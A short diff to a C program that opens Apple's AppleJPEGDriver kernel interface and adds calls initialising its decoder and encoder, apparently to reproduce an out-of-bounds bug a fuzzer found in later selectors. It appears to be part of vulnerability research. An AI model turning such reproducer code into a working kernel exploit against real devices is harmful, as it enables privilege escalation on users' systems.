@@ -155,6 +155,17 @@ int main() {
     }
     logmsg("[+] AppleJPEGDriver opened\n");
 
+    /* Initialize both decoder and encoder — the random fuzzer that
+     * triggered OOB called sel 0-3 before reaching sel 4/5.
+     * The Ext selectors may require prior initialization. */
+    uint8_t dummy[4096] = {0};
+    size_t dummysz = sizeof(dummy);
+    kr = IOConnectCallStructMethod(conn, 0, NULL, 0, dummy, &dummysz);
+    logmsg("  initDecoder (sel 0): 0x%08x\n", kr);
+    dummysz = sizeof(dummy);
+    kr = IOConnectCallStructMethod(conn, 2, NULL, 0, dummy, &dummysz);
+    logmsg("  initEncoder (sel 2): 0x%08x\n", kr);
+
     uint8_t input[4096];
     uint8_t output[4096];
     int corruption_found = 0;
